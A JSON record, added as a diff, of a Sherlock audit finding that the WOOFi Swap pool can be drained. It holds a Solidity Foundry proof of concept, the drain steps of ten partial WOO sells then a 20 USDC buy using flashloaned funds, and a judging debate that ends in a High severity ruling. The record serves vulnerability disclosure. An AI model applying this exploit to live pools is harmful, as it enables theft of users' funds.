@@ -1,0 +1,75 @@
+{
+  "assignment": {
+    "category": "collateral",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "collateral.factor_manipulation"
+    ],
+    "subcategory": "factor_manipulation"
+  },
+  "finding": {
+    "auditfirm_id": "3",
+    "auditfirms_auditfirm": {
+      "logo_square": "sherlock_square.png",
+      "name": "Sherlock"
+    },
+    "bookmarked": false,
+    "content": "Source: https://github.com/sherlock-audit/2024-03-woofi-swap-judging/issues/68 \n\nThe protocol has acknowledged this issue.\n\n## Found by \nmstpr-brainbot\n## Summary\nThe pool can be drained just as it was during the incident that occurred previously.\n## Vulnerability Detail\n`maxNotionalSwap` and `maxGamma` and the new math formula do not prevent the pool being drainable. Same attack vector that happent previously is still applicable:\nhttps://woo.org/blog/en/woofi-spmm-exploit-post-mortem\nhttps://rekt.news/woo-rekt/\n\nFlashloan 99989999999999999990000 (99_990) WOO\nSell WOO partially (in 10 pieces) assuming maxGamma |\u00a0maxNotionalSwap doesnt allow us to do it in one go\nSell 20 USDC and get 199779801821639475527975 (199_779) WOO\nRepay flashloan, pocket the rest of the 100K WOO.\n\n**Coded PoC:**\n```solidity\nfunction test_Exploit() public {\n        // Flashloan 99989999999999999990000 (99_990) WOO\n        // Sell WOO partially (in 10 pieces) assuming maxGamma |\u00a0maxNotionalSwap doesnt allow us to do it in one go\n        // Sell 20 USDC and get 199779801821639475527975 (199_779) WOO\n        // Repay flashloan, pocket the rest of the 100K WOO. \n\n        // Reference values: \n        // s = 0.1, p = 1, c = 0.0001 \n\n        // bootstrap the pool \n        uint usdcAmount = 100_0000_0_0000000000000_000;\n        deal(USDC, ADMIN, usdcAmount);\n        deal(WOO, ADMIN, usdcAmount);\n        deal(WETH, ADMIN, usdcAmount);\n        vm.startPrank(ADMIN);\n        IERC20(USDC).approve(address(pool), type(uint256).max);\n        IERC20(WOO).approve(address(pool), type(uint256).max);\n        IERC20(WETH).approve(address(pool), type(uint256).max);\n        pool.depositAll(USDC);\n        pool.depositAll(WOO);\n        pool.depositAll(WETH);\n        vm.stopPrank();\n        ////////////////////////\n\n        // fund mr TAPIR\n        vm.startPrank(TAPIR);\n        uint wooAmountForTapir = 9999 * 1e18 - 1000;\n        deal(WOO, TAPIR, wooAmountForTapir * 10);\n        IERC20(USDC).approve(address(router), type(uint256).max);\n        IERC20(WOO).approve(address(router), type(uint256).max);\n        IERC20(WETH).approve(address(router), type(uint256).max);\n        vm.stopPrank();\n        ////////////////////////\n        \n        // get the price before the swaps\n        (uint128 price, ) = oracle.woPrice(WOO);\n        console.log(\"Price before the swap\", price);\n\n        // here, we assume maxGamma and maxNotionalSwap can save us. However, due to how AMM behaves\n        // partial swaps in same tx will also work and it will be even more profitable! \n        uint cumulative;\n        for (uint i; i < 10; ++i) {\n            vm.prank(TAPIR);\n            cumulative += router.swap(WOO, USDC, wooAmountForTapir, 0, payable(TAPIR), TAPIR);\n        }\n\n        // how much we bought and what's the final swap? \n        console.log(\"USDC bought after swaps\", cumulative);\n        (price, ) = oracle.woPrice(WOO);\n        console.log(\"Price after swap\", price);\n\n        // sell 20 USDC, how much WOO we get? (199779801821639475527975)\n        vm.prank(TAPIR);\n        uint receivedWOO = router.swap(USDC, WOO, 20 * 1e6, 0, payable(TAPIR), TAPIR);\n        console.log(\"Received WOO\", receivedWOO); // 199779801821639475527975 (10x)\n        console.log(\"Total WOO flashloaned\", wooAmountForTapir * 10); // 99989999999999999990000\n\n        // attack is succesfull \n        assertGe(receivedWOO, wooAmountForTapir * 10);\n    }\n```\n## Impact\n\n## Code Snippet\nhttps://github.com/sherlock-audit/2024-03-woofi-swap/blob/65185691c91541e33f84b77d4c6290182f137092/WooPoolV2/contracts/WooPPV2.sol#L420-L465\n## Tool used\n\nManual Review\n\n## Recommendation\n\n\n\n## Discussion\n\n**fb-alexcq**\n\n\nThis extreme price-deviation case has already been handled by price check (against Chainlink) in our Wooracle's price function.\n\n\n\n**mstpr**\n\n@fb-alexcq \ncorrect, but some tokens like WOO does not have chainlink price feeds in other networks, in that case the attack is feasible\n\n**fb-alexcq**\n\nThanks for the feedback. \n\nWe already decided to never support any token which are unavailable in Chainlink, right after we got exploited a month ago. And this is the only way to fix it; otherwise, the project cannot run again.\n\n**WangSecurity**\n\nThe info about not using tokens that don't have Chainlink price feeds is not in README. Moreover, the README says any standard token. Therefore, aproppriate severity is High.\n\n**WangSecurity**\n\nI've consulted on this issue with the Head of Judging and decided to invalidate it, since such tokens wouln't be used. The README says \"any\" ERC20 token, therefore, it's expected tokens without the any weird traits will be used.\n\n**mstpr**\n\nEscalate\n\nEvery ERC20 can be used, tokens that does not have a a chainlink price feed set is not considered as \"weird\" tokens as per Sherlock:\nhttps://github.com/d-xo/weird-erc20\n\nAlso, the current scope of contracts indeed assumes that there can be tokens used that does not have chainlink price feeds\nhttps://github.com/sherlock-audit/2024-03-woofi-swap/blob/65185691c91541e33f84b77d4c6290182f137092/WooPoolV2/contracts/wooracle/WooracleV2_2.sol#L247-L255\n\nAdditionally, the README does not states that tokens that have no chainlink oracle will not be used. Though, this would be contradictory anyways since the current code has an extra logic to handle tokens without the chainlink price feed.\n\nAlso, the deployed chains are as follows in README:\nArbitrum, Optimism, Base, Avalanche, BSC, Polygon PoS, Mantle, Fantom, Polygon zkEVM, zkSync, Linea\nThere are lots of tokens that does not have chainlink price feed and have very high liquidity on some of them. For example, the WOO token has no price feeds, SOL token doesn't have price feed in Linea, zkSyncEVM, MATIC token doesn't have price feed in Linea, Scroll, Base etc. \n\nConsidering how serious the issue is and the above, this issue should be definitely considered as a high issue.\n\n**sherlock-admin2**\n\n> Escalate\n> \n> Every ERC20 can be used, tokens that does not have a a chainlink price feed set is not considered as \"weird\" tokens as per Sherlock:\n> https://github.com/d-xo/weird-erc20\n> \n> Also, the current scope of contracts indeed assumes that there can be tokens used that does not have chainlink price feeds\n> https://github.com/sherlock-audit/2024-03-woofi-swap/blob/65185691c91541e33f84b77d4c6290182f137092/WooPoolV2/contracts/wooracle/WooracleV2_2.sol#L247-L255\n> \n> Additionally, the README does not states that tokens that have no chainlink oracle will not be used. Though, this would be contradictory anyways since the current code has an extra logic to handle tokens without the chainlink price feed.\n> \n> Also, the deployed chains are as follows in README:\n> Arbitrum, Optimism, Base, Avalanche, BSC, Polygon PoS, Mantle, Fantom, Polygon zkEVM, zkSync, Linea\n> There are lots of tokens that does not have chainlink price feed and have very high liquidity on some of them. For example, the WOO token has no price feeds, SOL token doesn't have price feed in Linea, zkSyncEVM, MATIC token doesn't have price feed in Linea, Scroll, Base etc. \n> \n> Considering how serious the issue is and the above, this issue should be definitely considered as a high issue.\n\nYou've created a valid escalation!\n\nTo remove the escalation from consideration: Delete your comment.\n\nYou may delete or edit your escalation comment anytime before the 48-hour escalation window closes. After that, the escalation becomes final.\n\n**WangSecurity**\n\nAgree with everything that tapir says above, but want to note that I've consulted with the head of judging before making this decision. But, I agree that I may have phrased the problem not very clearly and will send what I've said to the head of judging about it.\n\nMy message: \"in some issues the problem is that tokens don't have chainlink's price feed, but the sponsor says they will only use tokens with the feeds.\"\n\nThe head of judging said this doesn't sound like a vulnerability.\n\nAfter that I also added: \"oh, sorry, I missed for the first one, it allowed to drain the entire pool, but still it required to whitelist tokens without the price feed, which they didn't intend to do.\" and head of judging is reacted with a thumbs up emoji.\n\nI don't say that tapir is wrong and agree with his reasons, therefore, I will accept it decision from the head of judging. Just wanted to note why it's invalidated.\n\n\n**Czar102**\n\nI think the fact that there are special fragments of code to handle the no oracle cases is a game-changer in this judgment. Without that detail, this would clearly be an admin misconfiguration, but it seems that tokens without a Chainlink feed were intended (or allowed) to be used.\n\nGiven that it wasn't noted anywhere (to my best knowledge) that this fragment of the code will never be used, i.e. all whitelisted tokens will have a Chainlink feed, I am planning to consider this a valid High severity issue. \n\n**WangSecurity**\n\nGreat issue @mstpr !\n\n**Czar102**\n\nResult:\nHigh\nUnique\n\n**sherlock-admin3**\n\nEscalations have been resolved successfully!\n\nEscalation status:\n- [mstpr](https://github.com/sherlock-audit/2024-03-woofi-swap-judging/issues/68/#issuecomment-2039575831): accepted",
+    "contest_id": "277",
+    "contest_link": "https://app.sherlock.xyz/audits/contests/277",
+    "contest_prize_txt": "31000 USDC",
+    "finders_count": 1,
+    "firm_logo_square": "sherlock_square.png",
+    "firm_name": "Sherlock",
+    "general_score": 4.666666666666667,
+    "github_link": "https://github.com/sherlock-audit/2024-03-woofi-swap-judging/issues/68",
+    "id": "31886",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "mstpr-brainbot"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Lending Pool"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Flash Loan"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "1324",
+    "protocol_name": "WOOFi Swap",
+    "protocols_protocol": {
+      "name": "WOOFi Swap",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 1
+        }
+      ]
+    },
+    "quality_score": 4.666666666666667,
+    "read": false,
+    "report_date": {},
+    "slug": "h-1-pool-can-be-drained-sherlock-woofi-swap-git",
+    "source_link": "",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report discusses a vulnerability found in the protocol that allows the pool to be drained, similar to a previous incident. The vulnerability was discovered by mstpr-brainbot and it is caused by the `maxNotionalSwap` and `maxGamma` functions not preventing the pool from being drained. This allows for an attack where a user can take out a flashloan of 99_990 WOO and sell it partially in 10 pieces, getting 199_779 WOO in return. This attack has been successfully tested and the code snippet is provided. The impact of this vulnerability is significant and the severity has been escalated to High. The tool used for this report was manual review and the recommendation is to handle tokens without a Chainlink price feed differently. There was some discussion about whether tokens without a Chainlink price feed would be used in the system, but it was ultimately decided that this vulnerability is valid and High severity. ",
+    "title": "H-1: Pool can be drained"
+  }
+}
